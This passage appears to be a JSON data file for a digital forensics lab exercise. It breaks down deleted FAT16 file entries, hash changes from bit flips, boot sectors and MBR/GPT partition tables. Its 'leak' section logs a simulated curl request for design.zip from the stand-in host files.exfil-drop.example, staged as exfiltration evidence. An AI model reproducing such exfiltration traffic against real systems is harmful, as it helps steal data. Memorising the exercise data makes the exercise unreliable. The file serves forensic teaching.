@@ -1,0 +1,5218 @@
+{
+ "leak": {
+  "total": 16,
+  "http": [
+   {
+    "n": 5,
+    "ts": 1735779630.03,
+    "src": "10.20.0.15",
+    "dst": "10.20.0.80",
+    "proto": "TCP",
+    "http": "request",
+    "line": "GET /wiki/weekly HTTP/1.1",
+    "host": "intranet.corp.example",
+    "agent": "Mozilla/5.0",
+    "body": 0,
+    "body_at": 484,
+    "body_hex": ""
+   },
+   {
+    "n": 6,
+    "ts": 1735779630.05,
+    "src": "10.20.0.80",
+    "dst": "10.20.0.15",
+    "proto": "TCP",
+    "http": "response",
+    "line": "HTTP/1.1 200 OK",
+    "host": null,
+    "agent": "",
+    "body": 12,
+    "body_at": 633,
+    "body_hex": "77 65 65 6B 6C 79 20 6E 6F 74 65 73"
+   },
+   {
+    "n": 13,
+    "ts": 1735780201.03,
+    "src": "10.20.0.15",
+    "dst": "203.0.113.9",
+    "proto": "TCP",
+    "http": "request",
+    "line": "GET /upload/design.zip HTTP/1.1",
+    "host": "files.exfil-drop.example",
+    "agent": "curl/7.81.0",
+    "body": 0,
+    "body_at": 1257,
+    "body_hex": ""
+   },
+   {
+    "n": 14,
+    "ts": 1735780201.05,
+    "src": "203.0.113.9",
+    "dst": "10.20.0.15",
+    "proto": "TCP",
+    "http": "response",
+    "line": "HTTP/1.1 200 OK",
+    "host": null,
+    "agent": "",
+    "body": 68,
+    "body_at": 1406,
+    "body_hex": "50 4B 03 04 00 00 00 00 00 00 00 00 00 00 00 00"
+   }
+  ]
+ },
+ "u01": {
+  "usb": {
+   "offset": 1128032,
+   "hex": "e5455349474e20205044462000000f23215a215a00000f23215a06000d180000",
+   "fields": [
+    {
+     "id": "mark",
+     "name": {
+      "ko": "이름 첫 바이트",
+      "en": "First byte of the name"
+     },
+     "offset": 1128032,
+     "size": 1,
+     "value": "E5"
+    },
+    {
+     "id": "name",
+     "name": {
+      "ko": "이름의 나머지",
+      "en": "Rest of the name"
+     },
+     "offset": 1128033,
+     "size": 7,
+     "value": "ESIGN"
+    },
+    {
+     "id": "ext",
+     "name": {
+      "ko": "확장자",
+      "en": "Extension"
+     },
+     "offset": 1128040,
+     "size": 3,
+     "value": "PDF"
+    },
+    {
+     "id": "attr",
+     "name": {
+      "ko": "속성",
+      "en": "Attributes"
+     },
+     "offset": 1128043,
+     "size": 1,
+     "value": "20"
+    },
+    {
+     "id": "made",
+     "name": {
+      "ko": "만든 시각과 날짜",
+      "en": "Created"
+     },
+     "offset": 1128045,
+     "size": 5,
+     "value": "2025-01-01 04:24:30"
+    },
+    {
+     "id": "read",
+     "name": {
+      "ko": "접근 날짜",
+      "en": "Accessed (date)"
+     },
+     "offset": 1128050,
+     "size": 2,
+     "value": "2025-01-01"
+    },
+    {
+     "id": "changed",
+     "name": {
+      "ko": "수정 시각과 날짜",
+      "en": "Modified"
+     },
+     "offset": 1128054,
+     "size": 4,
+     "value": "2025-01-01 04:24:30"
+    },
+    {
+     "id": "first",
+     "name": {
+      "ko": "시작 클러스터",
+      "en": "First cluster"
+     },
+     "offset": 1128058,
+     "size": 2,
+     "value": 6
+    },
+    {
+     "id": "size",
+     "name": {
+      "ko": "파일 크기",
+      "en": "File size"
+     },
+     "offset": 1128060,
+     "size": 4,
+     "value": 6157
+    }
+   ]
+  },
+  "basic": {
+   "offset": 1111584,
+   "hex": "e5484f544f3120204a50472000004b20215a215a00004b20215a0a003b680000",
+   "fields": [
+    {
+     "id": "mark",
+     "name": {
+      "ko": "이름 첫 바이트",
+      "en": "First byte of the name"
+     },
+     "offset": 1111584,
+     "size": 1,
+     "value": "E5"
+    },
+    {
+     "id": "name",
+     "name": {
+      "ko": "이름의 나머지",
+      "en": "Rest of the name"
+     },
+     "offset": 1111585,
+     "size": 7,
+     "value": "HOTO1"
+    },
+    {
+     "id": "ext",
+     "name": {
+      "ko": "확장자",
+      "en": "Extension"
+     },
+     "offset": 1111592,
+     "size": 3,
+     "value": "JPG"
+    },
+    {
+     "id": "attr",
+     "name": {
+      "ko": "속성",
+      "en": "Attributes"
+     },
+     "offset": 1111595,
+     "size": 1,
+     "value": "20"
+    },
+    {
+     "id": "made",
+     "name": {
+      "ko": "만든 시각과 날짜",
+      "en": "Created"
+     },
+     "offset": 1111597,
+     "size": 5,
+     "value": "2025-01-01 04:02:22"
+    },
+    {
+     "id": "read",
+     "name": {
+      "ko": "접근 날짜",
+      "en": "Accessed (date)"
+     },
+     "offset": 1111602,
+     "size": 2,
+     "value": "2025-01-01"
+    },
+    {
+     "id": "changed",
+     "name": {
+      "ko": "수정 시각과 날짜",
+      "en": "Modified"
+     },
+     "offset": 1111606,
+     "size": 4,
+     "value": "2025-01-01 04:02:22"
+    },
+    {
+     "id": "first",
+     "name": {
+      "ko": "시작 클러스터",
+      "en": "First cluster"
+     },
+     "offset": 1111610,
+     "size": 2,
+     "value": 10
+    },
+    {
+     "id": "size",
+     "name": {
+      "ko": "파일 크기",
+      "en": "File size"
+     },
+     "offset": 1111612,
+     "size": 4,
+     "value": 26683
+    }
+   ]
+  }
+ },
+ "u02": {
+  "weekly": {
+   "sha256": "a65c58c21af314d2781714eeeabe8bcb7eab494aa4621e061e73996b62659f1a",
+   "size": 2499,
+   "at": 100,
+   "row": 96,
+   "before": "6C",
+   "after": "6D",
+   "before_bits": "01101100",
+   "after_bits": "01101101",
+   "copies": [
+    {
+     "id": "flip",
+     "name": "WEEKLY-1.TXT",
+     "size": 2499,
+     "sha256": "2bf9e4b3599366a4440456e3e63a93e03df4289d6975f9d966f9086e812f8ab2",
+     "hex": "9c2e0a636d757374657220ed8380ec9e84eb9dbcec9db820eb8db0ec9db4ed84",
+     "changed": [
+      100
+     ]
+    },
+    {
+     "id": "same",
+     "name": "WEEKLY-2.TXT",
+     "size": 2499,
+     "sha256": "a65c58c21af314d2781714eeeabe8bcb7eab494aa4621e061e73996b62659f1a",
+     "hex": "9c2e0a636c757374657220ed8380ec9e84eb9dbcec9db820eb8db0ec9db4ed84",
+     "changed": []
+    },
+    {
+     "id": "cut",
+     "name": "WEEKLY-3.TXT",
+     "size": 2498,
+     "sha256": "09cbb99469f820b8e653093f392642f257387943135224b255aaf19a978c7d26",
+     "hex": "9c2e0a636c757374657220ed8380ec9e84eb9dbcec9db820eb8db0ec9db4ed84",
+     "changed": []
+    }
+   ]
+  },
+  "budget": {
+   "sha256": "350a936d40ea70027dcd6c2b012f11256ed71ebbfce09c101bd537f36df47abb",
+   "size": 3000,
+   "at": 2222,
+   "row": 2208,
+   "before": "B1",
+   "after": "B9",
+   "before_bits": "10110001",
+   "after_bits": "10111001",
+   "copies": [
+    {
+     "id": "flip",
+     "name": "BUDGET-C.TXT",
+     "size": 3000,
+     "sha256": "4de159793e211657d9a9a2778c90536421fa869f608c990efbdfeb05d21e7cd3",
+     "hex": "9dbc20ed8c8cec9dbc20eca69deab9b020ec8b9cec8aa4ed859c2074696d656c",
+     "changed": [
+      2222
+     ]
+    },
+    {
+     "id": "same",
+     "name": "BUDGET-A.TXT",
+     "size": 3000,
+     "sha256": "350a936d40ea70027dcd6c2b012f11256ed71ebbfce09c101bd537f36df47abb",
+     "hex": "9dbc20ed8c8cec9dbc20eca69deab1b020ec8b9cec8aa4ed859c2074696d656c",
+     "changed": []
+    },
+    {
+     "id": "cut",
+     "name": "BUDGET-B.TXT",
+     "size": 2999,
+     "sha256": "f1e3cb0148ba52fcb75665684b6c0ee476bf04281a3e0ad038993a6ad3e43932",
+     "hex": "9dbc20ed8c8cec9dbc20eca69deab1b020ec8b9cec8aa4ed859c2074696d656c",
+     "changed": []
+    }
+   ]
+  }
+ },
+ "u03": {
+  "size": 16777216,
+  "sectors": 32768,
+  "boot": {
+   "offset": 1048576,
+   "hex": "eb3c90484e4446434c414200020201000200020078f83d003f00ff000008000000000000800029a9557c9b574f524b5553422020202046415431362020200000",
+   "fields": [
+    {
+     "id": "jump",
+     "name": {
+      "ko": "점프 명령",
+      "en": "Jump"
+     },
+     "offset": 1048576,
+     "size": 3,
+     "value": "EB 3C 90"
+    },
+    {
+     "id": "oem",
+     "name": {
+      "ko": "만든 프로그램 이름",
+      "en": "OEM name"
+     },
+     "offset": 1048579,
+     "size": 8,
+     "value": "HNDFCLAB"
+    },
+    {
+     "id": "bps",
+     "name": {
+      "ko": "섹터당 바이트",
+      "en": "Bytes per sector"
+     },
+     "offset": 1048587,
+     "size": 2,
+     "value": 512
+    },
+    {
+     "id": "spc",
+     "name": {
+      "ko": "클러스터당 섹터",
+      "en": "Sectors per cluster"
+     },
+     "offset": 1048589,
+     "size": 1,
+     "value": 2
+    },
+    {
+     "id": "res",
+     "name": {
+      "ko": "예약 섹터",
+      "en": "Reserved sectors"
+     },
+     "offset": 1048590,
+     "size": 2,
+     "value": 1
+    },
+    {
+     "id": "fats",
+     "name": {
+      "ko": "FAT 개수",
+      "en": "FAT count"
+     },
+     "offset": 1048592,
+     "size": 1,
+     "value": 2
+    },
+    {
+     "id": "hidden",
+     "name": {
+      "ko": "앞에 있는 섹터 수 (hidden sectors)",
+      "en": "Hidden sectors"
+     },
+     "offset": 1048604,
+     "size": 4,
+     "value": 2048
+    },
+    {
+     "id": "fs",
+     "name": {
+      "ko": "파일시스템 이름",
+      "en": "File system name"
+     },
+     "offset": 1048630,
+     "size": 8,
+     "value": "FAT16"
+    }
+   ]
+  },
+  "part_lba": 2048,
+  "part_offset": 1048576,
+  "work_lba": 2203,
+  "work_offset": 1127936,
+  "work_before": 1127424,
+  "work": {
+   "offset": 1127936,
+   "hex": "2e202020202020202020201000004c19215a215a00004c19215a0200000000002e2e2020202020202020201000004c19215a215a00004c19215a0000000000005745454b4c5920205458542000004120215a215a00004120215a0300c3090000e5455349474e20205044462000000f23215a215a00000f23215a06000d180000",
+   "fields": []
+  },
+  "gpt_boot": {
+   "offset": 1048576,
+   "hex": "eb58904d544f4f3430333200020120000200000000f800003f00ff00000800000040010076020000000000000200000001000600000000000000000000000000",
+   "fields": [
+    {
+     "id": "jump",
+     "name": {
+      "ko": "점프 명령",
+      "en": "Jump"
+     },
+     "offset": 1048576,
+     "size": 3,
+     "value": "EB 58 90"
+    },
+    {
+     "id": "oem",
+     "name": {
+      "ko": "만든 프로그램 이름",
+      "en": "OEM name"
+     },
+     "offset": 1048579,
+     "size": 8,
+     "value": "MTOO4032"
+    },
+    {
+     "id": "bps",
+     "name": {
+      "ko": "섹터당 바이트",
+      "en": "Bytes per sector"
+     },
+     "offset": 1048587,
+     "size": 2,
+     "value": 512
+    },
+    {
+     "id": "spc",
+     "name": {
+      "ko": "클러스터당 섹터",
+      "en": "Sectors per cluster"
+     },
+     "offset": 1048589,
+     "size": 1,
+     "value": 1
+    },
+    {
+     "id": "res",
+     "name": {
+      "ko": "예약 섹터",
+      "en": "Reserved sectors"
+     },
+     "offset": 1048590,
+     "size": 2,
+     "value": 32
+    },
+    {
+     "id": "fats",
+     "name": {
+      "ko": "FAT 개수",
+      "en": "FAT count"
+     },
+     "offset": 1048592,
+     "size": 1,
+     "value": 2
+    },
+    {
+     "id": "hidden",
+     "name": {
+      "ko": "앞에 있는 섹터 수 (hidden sectors)",
+      "en": "Hidden sectors"
+     },
+     "offset": 1048604,
+     "size": 4,
+     "value": 2048
+    }
+   ]
+  },
+  "gpt_fat_lba": 2080,
+  "gpt_fat_offset": 1064960,
+  "spots": [
+   {
+    "lba": 0,
+    "offset": 0,
+    "hex": "0000000000000000000000000000000000000000000000000000000000000000"
+   },
+   {
+    "lba": 1,
+    "offset": 512,
+    "hex": "0000000000000000000000000000000000000000000000000000000000000000"
+   },
+   {
+    "lba": 2047,
+    "offset": 1048064,
+    "hex": "0000000000000000000000000000000000000000000000000000000000000000"
+   },
+   {
+    "lba": 2048,
+    "offset": 1048576,
+    "hex": "eb3c90484e4446434c414200020201000200020078f83d003f00ff0000080000"
+   },
+   {
+    "lba": 2171,
+    "offset": 1111552,
+    "hex": "574f524b202020202020201000004c19215a215a00004c19215a020000000000"
+   },
+   {
+    "lba": 2203,
+    "offset": 1127936,
+    "hex": "2e202020202020202020201000004c19215a215a00004c19215a020000000000"
+   }
+  ]
+ },
+ "u04": {
+  "mbr": {
+   "offset": 446,
+   "hex": "00feffff0efeffff0008000000780000",
+   "fields": [
+    {
+     "id": "status",
+     "name": {
+      "ko": "상태",
+      "en": "Status"
+     },
+     "offset": 446,
+     "size": 1,
+     "value": "00"
+    },
+    {
+     "id": "chs1",
+     "name": {
+      "ko": "CHS 시작 (LBA를 쓰면 보지 않음)",
+      "en": "CHS first (not used with LBA)"
+     },
+     "offset": 447,
+     "size": 3,
+     "value": "FE FF FF"
+    },
+    {
+     "id": "type",
+     "name": {
+      "ko": "파티션 유형",
+      "en": "Partition type"
+     },
+     "offset": 450,
+     "size": 1,
+     "value": "0E"
+    },
+    {
+     "id": "chs2",
+     "name": {
+      "ko": "CHS 끝 (LBA를 쓰면 보지 않음)",
+      "en": "CHS last (not used with LBA)"
+     },
+     "offset": 451,
+     "size": 3,
+     "value": "FE FF FF"
+    },
+    {
+     "id": "lba",
+     "name": {
+      "ko": "시작 LBA",
+      "en": "Start LBA"
+     },
+     "offset": 454,
+     "size": 4,
+     "value": 2048
+    },
+    {
+     "id": "count",
+     "name": {
+      "ko": "섹터 수",
+      "en": "Sector count"
+     },
+     "offset": 458,
+     "size": 4,
+     "value": 30720
+    }
+   ]
+  },
+  "mbr_boot": {
+   "offset": 1048576,
+   "hex": "eb3c90484e4446434c414200020201000200020078f83d003f00ff0000080000000000008000295051f1cb4446434c4142202020202046415431362020200000",
+   "fields": [
+    {
+     "id": "jump",
+     "name": {
+      "ko": "점프 명령",
+      "en": "Jump"
+     },
+     "offset": 1048576,
+     "size": 3,
+     "value": "EB 3C 90"
+    },
+    {
+     "id": "oem",
+     "name": {
+      "ko": "만든 프로그램 이름",
+      "en": "OEM name"
+     },
+     "offset": 1048579,
+     "size": 8,
+     "value": "HNDFCLAB"
+    },
+    {
+     "id": "bps",
+     "name": {
+      "ko": "섹터당 바이트",
+      "en": "Bytes per sector"
+     },
+     "offset": 1048587,
+     "size": 2,
+     "value": 512
+    },
+    {
+     "id": "spc",
+     "name": {
+      "ko": "클러스터당 섹터",
+      "en": "Sectors per cluster"
+     },
+     "offset": 1048589,
+     "size": 1,
+     "value": 2
+    },
+    {
+     "id": "res",
+     "name": {
+      "ko": "예약 섹터",
+      "en": "Reserved sectors"
+     },
+     "offset": 1048590,
+     "size": 2,
+     "value": 1
+    },
+    {
+     "id": "fats",
+     "name": {
+      "ko": "FAT 개수",
+      "en": "FAT count"
+     },
+     "offset": 1048592,
+     "size": 1,
+     "value": 2
+    },
+    {
+     "id": "hidden",
+     "name": {
+      "ko": "앞에 있는 섹터 수 (hidden sectors)",
+      "en": "Hidden sectors"
+     },
+     "offset": 1048604,
+     "size": 4,
+     "value": 2048
+    },
+    {
+     "id": "fs",
+     "name": {
+      "ko": "파일시스템 이름",
+      "en": "File system name"
+     },
+     "offset": 1048630,
+     "size": 8,
+     "value": "FAT16"
+    }
+   ]
+  },
+  "protective": {
+   "offset": 446,
+   "hex": "00000200eeffffff0100000021480100",
+   "fields": [
+    {
+     "id": "status",
+     "name": {
+      "ko": "상태",
+      "en": "Status"
+     },
+     "offset": 446,
+     "size": 1,
+     "value": "00"
+    },
+    {
+     "id": "chs1",
+     "name": {
+      "ko": "CHS 시작 (LBA를 쓰면 보지 않음)",
+      "en": "CHS first (not used with LBA)"
+     },
+     "offset": 447,
+     "size": 3,
+     "value": "00 02 00"
+    },
+    {
+     "id": "type",
+     "name": {
+      "ko": "파티션 유형",
+      "en": "Partition type"
+     },
+     "offset": 450,
+     "size": 1,
+     "value": "EE"
+    },
+    {
+     "id": "chs2",
+     "name": {
+      "ko": "CHS 끝 (LBA를 쓰면 보지 않음)",
+      "en": "CHS last (not used with LBA)"
+     },
+     "offset": 451,
+     "size": 3,
+     "value": "FF FF FF"
+    },
+    {
+     "id": "lba",
+     "name": {
+      "ko": "시작 LBA",
+      "en": "Start LBA"
+     },
+     "offset": 454,
+     "size": 4,
+     "value": 1
+    },
+    {
+     "id": "count",
+     "name": {
+      "ko": "섹터 수",
+      "en": "Sector count"
+     },
+     "offset": 458,
+     "size": 4,
+     "value": 84001
+    }
+   ]
+  },
+  "header": {
+   "offset": 512,
+   "hex": "4546492050415254000001005c000000ccd12d3c000000000100000000000000214801000000000022000000000000000048010000000000c83b277ef5be6160e09cd03694e4fe1002000000000000008000000080000000fda8805d00000000",
+   "fields": [
+    {
+     "id": "sig",
+     "name": {
+      "ko": "시그니처",
+      "en": "Signature"
+     },
+     "offset": 512,
+     "size": 8,
+     "value": "EFI PART"
+    },
+    {
+     "id": "rev",
+     "name": {
+      "ko": "판",
+      "en": "Revision"
+     },
+     "offset": 520,
+     "size": 4,
+     "value": "00 00 01 00"
+    },
+    {
+     "id": "hsize",
+     "name": {
+      "ko": "헤더 크기",
+      "en": "Header size"
+     },
+     "offset": 524,
+     "size": 4,
+     "value": 92
+    },
+    {
+     "id": "hcrc",
+     "name": {
+      "ko": "헤더 CRC32",
+      "en": "Header CRC32"
+     },
+     "offset": 528,
+     "size": 4,
+     "value": "CC D1 2D 3C"
+    },
+    {
+     "id": "here",
+     "name": {
+      "ko": "이 헤더의 LBA",
+      "en": "This header's LBA"
+     },
+     "offset": 536,
+     "size": 8,
+     "value": 1
+    },
+    {
+     "id": "other",
+     "name": {
+      "ko": "반대쪽 헤더의 LBA",
+      "en": "The other header's LBA"
+     },
+     "offset": 544,
+     "size": 8,
+     "value": 84001
+    },
+    {
+     "id": "first",
+     "name": {
+      "ko": "쓸 수 있는 첫 LBA",
+      "en": "First usable LBA"
+     },
+     "offset": 552,
+     "size": 8,
+     "value": 34
+    },
+    {
+     "id": "last",
+     "name": {
+      "ko": "쓸 수 있는 끝 LBA",
+      "en": "Last usable LBA"
+     },
+     "offset": 560,
+     "size": 8,
+     "value": 83968
+    },
+    {
+     "id": "guid",
+     "name": {
+      "ko": "디스크 GUID",
+      "en": "Disk GUID"
+     },
+     "offset": 568,
+     "size": 16,
+     "value": "C8 3B 27 7E F5 BE 61 60 E0 9C D0 36 94 E4 FE 10"
+    },
+    {
+     "id": "entries",
+     "name": {
+      "ko": "항목 배열의 LBA",
+      "en": "Entry array LBA"
+     },
+     "offset": 584,
+     "size": 8,
+     "value": 2
+    },
+    {
+     "id": "n",
+     "name": {
+      "ko": "항목 수",
+      "en": "Entry count"
+     },
+     "offset": 592,
+     "size": 4,
+     "value": 128
+    },
+    {
+     "id": "esize",
+     "name": {
+      "ko": "항목 하나의 크기",
+      "en": "Entry size"
+     },
+     "offset": 596,
+     "size": 4,
+     "value": 128
+    },
+    {
+     "id": "ecrc",
+     "name": {
+      "ko": "항목 배열 CRC32",
+      "en": "Entry array CRC32"
+     },
+     "offset": 600,
+     "size": 4,
+     "value": "FD A8 80 5D"
+    }
+   ]
+  },
+  "entry": {
+   "offset": 1024,
+   "hex": "a2a0d0ebe5b9334487c068b6b72699c7c0d83cce57ead76aaf475e901575205a0008000000000000ff4701000000000000000000000000004400460043002d004c004100420000000000000000000000",
+   "fields": [
+    {
+     "id": "ptype",
+     "name": {
+      "ko": "파티션 유형 GUID",
+      "en": "Partition type GUID"
+     },
+     "offset": 1024,
+     "size": 16,
+     "value": "A2 A0 D0 EB E5 B9 33 44 87 C0 68 B6 B7 26 99 C7"
+    },
+    {
+     "id": "pguid",
+     "name": {
+      "ko": "파티션 GUID",
+      "en": "Partition GUID"
+     },
+     "offset": 1040,
+     "size": 16,
+     "value": "C0 D8 3C CE 57 EA D7 6A AF 47 5E 90 15 75 20 5A"
+    },
+    {
+     "id": "lba",
+     "name": {
+      "ko": "시작 LBA",
+      "en": "Start LBA"
+     },
+     "offset": 1056,
+     "size": 8,
+     "value": 2048
+    },
+    {
+     "id": "end",
+     "name": {
+      "ko": "끝 LBA (이 섹터까지 포함)",
+      "en": "Last LBA (inclusive)"
+     },
+     "offset": 1064,
+     "size": 8,
+     "value": 83967
+    },
+    {
+     "id": "attr",
+     "name": {
+      "ko": "속성",
+      "en": "Attributes"
+     },
+     "offset": 1072,
+     "size": 8,
+     "value": "00 00 00 00 00 00 00 00"
+    },
+    {
+     "id": "name",
+     "name": {
+      "ko": "이름 (UTF-16)",
+      "en": "Name (UTF-16)"
+     },
+     "offset": 1080,
+     "size": 24,
+     "value": "DFC-LAB"
+    }
+   ]
+  },
+  "backup": {
+   "offset": 43008512,
+   "hex": "4546492050415254000001005c000000d459de51000000002148010000000000010000000000000022000000000000000048010000000000c83b277ef5be6160e09cd03694e4fe1001480100000000008000000080000000fda8805d00000000",
+   "fields": [
+    {
+     "id": "sig",
+     "name": {
+      "ko": "시그니처",
+      "en": "Signature"
+     },
+     "offset": 43008512,
+     "size": 8,
+     "value": "EFI PART"
+    },
+    {
+     "id": "rev",
+     "name": {
+      "ko": "판",
+      "en": "Revision"
+     },
+     "offset": 43008520,
+     "size": 4,
+     "value": "00 00 01 00"
+    },
+    {
+     "id": "hsize",
+     "name": {
+      "ko": "헤더 크기",
+      "en": "Header size"
+     },
+     "offset": 43008524,
+     "size": 4,
+     "value": 92
+    },
+    {
+     "id": "hcrc",
+     "name": {
+      "ko": "헤더 CRC32",
+      "en": "Header CRC32"
+     },
+     "offset": 43008528,
+     "size": 4,
+     "value": "D4 59 DE 51"
+    },
+    {
+     "id": "here",
+     "name": {
+      "ko": "이 헤더의 LBA",
+      "en": "This header's LBA"
+     },
+     "offset": 43008536,
+     "size": 8,
+     "value": 84001
+    },
+    {
+     "id": "other",
+     "name": {
+      "ko": "반대쪽 헤더의 LBA",
+      "en": "The other header's LBA"
+     },
+     "offset": 43008544,
+     "size": 8,
+     "value": 1
+    },
+    {
+     "id": "first",
+     "name": {
+      "ko": "쓸 수 있는 첫 LBA",
+      "en": "First usable LBA"
+     },
+     "offset": 43008552,
+     "size": 8,
+     "value": 34
+    },
+    {
+     "id": "last",
+     "name": {
+      "ko": "쓸 수 있는 끝 LBA",
+      "en": "Last usable LBA"
+     },
+     "offset": 43008560,
+     "size": 8,
+     "value": 83968
+    },
+    {
+     "id": "guid",
+     "name": {
+      "ko": "디스크 GUID",
+      "en": "Disk GUID"
+     },
+     "offset": 43008568,
+     "size": 16,
+     "value": "C8 3B 27 7E F5 BE 61 60 E0 9C D0 36 94 E4 FE 10"
+    },
+    {
+     "id": "entries",
+     "name": {
+      "ko": "항목 배열의 LBA",
+      "en": "Entry array LBA"
+     },
+     "offset": 43008584,
+     "size": 8,
+     "value": 83969
+    },
+    {
+     "id": "n",
+     "name": {
+      "ko": "항목 수",
+      "en": "Entry count"
+     },
+     "offset": 43008592,
+     "size": 4,
+     "value": 128
+    },
+    {
+     "id": "esize",
+     "name": {
+      "ko": "항목 하나의 크기",
+      "en": "Entry size"
+     },
+     "offset": 43008596,
+     "size": 4,
+     "value": 128
+    },
+    {
+     "id": "ecrc",
+     "name": {
+      "ko": "항목 배열 CRC32",
+      "en": "Entry array CRC32"
+     },
+     "offset": 43008600,
+     "size": 4,
+     "value": "FD A8 80 5D"
+    }
+   ]
+  },
+  "size": 43009024,
+  "last_lba": 84001,
+  "backup_offset": 43008512,
+  "crc_primary": true,
+  "crc_backup": true,
+  "start": 2048,
+  "start_offset": 1048576,
+  "end": 83967,
+  "end_offset": 42991104,
+  "end_swapped": 18394672302529708032,
+  "wiped": {
+   "offset": 446,
+   "hex": "00000000000000000000000000000000",
+   "fields": [
+    {
+     "id": "status",
+     "name": {
+      "ko": "상태",
+      "en": "Status"
+     },
+     "offset": 446,
+     "size": 1,
+     "value": "00"
+    },
+    {
+     "id": "chs1",
+     "name": {
+      "ko": "CHS 시작 (LBA를 쓰면 보지 않음)",
+      "en": "CHS first (not used with LBA)"
+     },
+     "offset": 447,
+     "size": 3,
+     "value": "00 00 00"
+    },
+    {
+     "id": "type",
+     "name": {
+      "ko": "파티션 유형",
+      "en": "Partition type"
+     },
+     "offset": 450,
+     "size": 1,
+     "value": "00"
+    },
+    {
+     "id": "chs2",
+     "name": {
+      "ko": "CHS 끝 (LBA를 쓰면 보지 않음)",
+      "en": "CHS last (not used with LBA)"
+     },
+     "offset": 451,
+     "size": 3,
+     "value": "00 00 00"
+    },
+    {
+     "id": "lba",
+     "name": {
+      "ko": "시작 LBA",
+      "en": "Start LBA"
+     },
+     "offset": 454,
+     "size": 4,
+     "value": 0
+    },
+    {
+     "id": "count",
+     "name": {
+      "ko": "섹터 수",
+      "en": "Sector count"
+     },
+     "offset": 458,
+     "size": 4,
+     "value": 0
+    }
+   ]
+  },
+  "found": [
+   {
+    "fs": "FAT16",
+    "start_lba": 2048,
+    "offset": 1048576,
+    "sectors": 30720,
+    "entries": 8
+   }
+  ],
+  "found_boot": {
+   "offset": 1048576,
+   "hex": "eb3c90484e4446434c414200020201000200020078f83d003f00ff000008000000000000800029206cc3794446434c4142202020202046415431362020200000",
+   "fields": [
+    {
+     "id": "jump",
+     "name": {
+      "ko": "점프 명령",
+      "en": "Jump"
+     },
+     "offset": 1048576,
+     "size": 3,
+     "value": "EB 3C 90"
+    },
+    {
+     "id": "oem",
+     "name": {
+      "ko": "만든 프로그램 이름",
+      "en": "OEM name"
+     },
+     "offset": 1048579,
+     "size": 8,
+     "value": "HNDFCLAB"
+    },
+    {
+     "id": "bps",
+     "name": {
+      "ko": "섹터당 바이트",
+      "en": "Bytes per sector"
+     },
+     "offset": 1048587,
+     "size": 2,
+     "value": 512
+    },
+    {
+     "id": "spc",
+     "name": {
+      "ko": "클러스터당 섹터",
+      "en": "Sectors per cluster"
+     },
+     "offset": 1048589,
+     "size": 1,
+     "value": 2
+    },
+    {
+     "id": "res",
+     "name": {
+      "ko": "예약 섹터",
+      "en": "Reserved sectors"
+     },
+     "offset": 1048590,
+     "size": 2,
+     "value": 1
+    },
+    {
+     "id": "fats",
+     "name": {
+      "ko": "FAT 개수",
+      "en": "FAT count"
+     },
+     "offset": 1048592,
+     "size": 1,
+     "value": 2
+    },
+    {
+     "id": "hidden",
+     "name": {
+      "ko": "앞에 있는 섹터 수 (hidden sectors)",
+      "en": "Hidden sectors"
+     },
+     "offset": 1048604,
+     "size": 4,
+     "value": 2048
+    },
+    {
+     "id": "fs",
+     "name": {
+      "ko": "파일시스템 이름",
+      "en": "File system name"
+     },
+     "offset": 1048630,
+     "size": 8,
+     "value": "FAT16"
+    }
+   ]
+  }
+ },
+ "u05": {
+  "report": {
+   "offset": 1128000,
+   "hex": "5245504f525420205044462000005011215a215a00005011215a03009d0d0000",
+   "fields": [
+    {
+     "id": "mark",
+     "name": {
+      "ko": "이름 첫 바이트",
+      "en": "First byte of the name"
+     },
+     "offset": 1128000,
+     "size": 1,
+     "value": "52"
+    },
+    {
+     "id": "name",
+     "name": {
+      "ko": "이름의 나머지",
+      "en": "Rest of the name"
+     },
+     "offset": 1128001,
+     "size": 7,
+     "value": "EPORT"
+    },
+    {
+     "id": "ext",
+     "name": {
+      "ko": "확장자",
+      "en": "Extension"
+     },
+     "offset": 1128008,
+     "size": 3,
+     "value": "PDF"
+    },
+    {
+     "id": "attr",
+     "name": {
+      "ko": "속성",
+      "en": "Attributes"
+     },
+     "offset": 1128011,
+     "size": 1,
+     "value": "20"
+    },
+    {
+     "id": "made",
+     "name": {
+      "ko": "만든 시각과 날짜",
+      "en": "Created"
+     },
+     "offset": 1128013,
+     "size": 5,
+     "value": "2025-01-01 02:10:32"
+    },
+    {
+     "id": "read",
+     "name": {
+      "ko": "접근 날짜",
+      "en": "Accessed (date)"
+     },
+     "offset": 1128018,
+     "size": 2,
+     "value": "2025-01-01"
+    },
+    {
+     "id": "changed",
+     "name": {
+      "ko": "수정 시각과 날짜",
+      "en": "Modified"
+     },
+     "offset": 1128022,
+     "size": 4,
+     "value": "2025-01-01 02:10:32"
+    },
+    {
+     "id": "first",
+     "name": {
+      "ko": "시작 클러스터",
+      "en": "First cluster"
+     },
+     "offset": 1128026,
+     "size": 2,
+     "value": 3
+    },
+    {
+     "id": "size",
+     "name": {
+      "ko": "파일 크기",
+      "en": "File size"
+     },
+     "offset": 1128028,
+     "size": 4,
+     "value": 3485
+    }
+   ]
+  },
+  "budget": {
+   "offset": 1128032,
+   "hex": "e555444745542020545854200000bb13215a215a0000bb13215a0700b80b0000",
+   "fields": [
+    {
+     "id": "mark",
+     "name": {
+      "ko": "이름 첫 바이트",
+      "en": "First byte of the name"
+     },
+     "offset": 1128032,
+     "size": 1,
+     "value": "E5"
+    },
+    {
+     "id": "name",
+     "name": {
+      "ko": "이름의 나머지",
+      "en": "Rest of the name"
+     },
+     "offset": 1128033,
+     "size": 7,
+     "value": "UDGET"
+    },
+    {
+     "id": "ext",
+     "name": {
+      "ko": "확장자",
+      "en": "Extension"
+     },
+     "offset": 1128040,
+     "size": 3,
+     "value": "TXT"
+    },
+    {
+     "id": "attr",
+     "name": {
+      "ko": "속성",
+      "en": "Attributes"
+     },
+     "offset": 1128043,
+     "size": 1,
+     "value": "20"
+    },
+    {
+     "id": "made",
+     "name": {
+      "ko": "만든 시각과 날짜",
+      "en": "Created"
+     },
+     "offset": 1128045,
+     "size": 5,
+     "value": "2025-01-01 02:29:54"
+    },
+    {
+     "id": "read",
+     "name": {
+      "ko": "접근 날짜",
+      "en": "Accessed (date)"
+     },
+     "offset": 1128050,
+     "size": 2,
+     "value": "2025-01-01"
+    },
+    {
+     "id": "changed",
+     "name": {
+      "ko": "수정 시각과 날짜",
+      "en": "Modified"
+     },
+     "offset": 1128054,
+     "size": 4,
+     "value": "2025-01-01 02:29:54"
+    },
+    {
+     "id": "first",
+     "name": {
+      "ko": "시작 클러스터",
+      "en": "First cluster"
+     },
+     "offset": 1128058,
+     "size": 2,
+     "value": 7
+    },
+    {
